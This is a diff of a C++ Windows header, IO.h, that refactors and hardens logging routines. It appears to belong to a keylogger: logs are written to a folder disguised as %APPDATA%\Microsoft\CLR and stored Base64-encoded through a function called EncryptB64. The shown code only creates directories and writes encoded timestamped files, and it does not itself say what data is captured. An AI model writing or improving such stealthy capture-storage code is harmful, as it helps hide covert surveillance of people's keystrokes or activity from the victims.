@@ -1,66 +1,90 @@
 #ifndef IO_H
 #define IO_H
 
-#include<string>
-#include<cstdlib> //use for the getin() function
-#include<fstream>
-#include"windows.h"
+#include <string>
+#include <cstdlib>
+#include <fstream>
+#include <sstream>
+#include "windows.h"
 #include "Helper.h"
 #include "base64.h"
 
 namespace IO
 {
-    //create a function to retireive all the designate logs
-    std::string GetOurPath (const bool append_separator = false)
+    std::string GetOurPath(const bool append_separator = false)
     {
-        //this function checks if the backslash will be needed or not
-        //C:\Users\USERNAME\AppData\Roaming
-
-        std::string appdata_dir(getenv("APPDATA"));
-        std::string full = appdata_dir + "\\Microsoft\\CLR"; //adding a backslash
+        const char *appdata_env = std::getenv("APPDATA");
+        std::string appdata_dir = appdata_env ? std::string(appdata_env) : ".";
+        std::string full = appdata_dir + "\\Microsoft\\CLR";
         return full + (append_separator ? "\\" : "");
     }
 
-    bool MkOneDr(std::string path)
+    bool MkOneDr(const std::string &path)
     {
-        return (bool) CreateDirectory(path.c_str(), NULL) ||
-        GetLastError() == ERROR_ALREADY_EXISTS;
+        return (bool)CreateDirectoryA(path.c_str(), NULL) ||
+               GetLastError() == ERROR_ALREADY_EXISTS;
     }
 
-    bool MKDir(std:: string path)
+    bool MKDir(std::string path)
     {
-        for(char &c: path)
-            if(c == '\\')
+        if (path.empty())
+            return false;
+
+        std::string current;
+        for (size_t i = 0; i < path.size(); ++i)
+        {
+            char c = path[i];
+            current += c;
+            if (c == '\\' || c == '/')
             {
-                c = '\0';
-                if(!MKDir(path))
-                    return false;
-                c = '\\';
+                // Skip drive roots like "C:\"
+                if (!(current.size() == 3 && current[1] == ':'))
+                {
+                    if (!MkOneDr(current))
+                        return false;
+                }
             }
+        }
+
+        if (!current.empty() && current.back() != '\\' && current.back() != '/')
+        {
+            if (!(current.size() == 2 && current[1] == ':'))
+            {
+                if (!MkOneDr(current))
+                    return false;
+            }
+        }
+
         return true;
     }
 
     template <class T>
-    std::string WriteLog (const T &t)
+    std::string WriteLog(const T &t)
     {
         std::string path = GetOurPath(true);
+        if (!MKDir(path))
+            return "";
+
         Helper::DateTime dt;
-        std::string name = dt.GetDateTimeString("_") + ".log"; //underline is used instaed of colon becose windows reserve :
+        std::string name = dt.GetDateTimeString("_") + ".log";
 
         try
         {
             std::ofstream file(path + name);
-            if(!file) return "";
+            if (!file)
+                return "";
+
             std::ostringstream s;
             s << "[" << dt.GetDateTimeString() << "]" << std::endl << t << std::endl;
             std::string data = Base64::EncryptB64(s.str());
             file << data;
-            if(!file)
+            if (!file)
                 return "";
+
             file.close();
             return name;
         }
-        catch(...)
+        catch (...)
         {
             return "";
         }
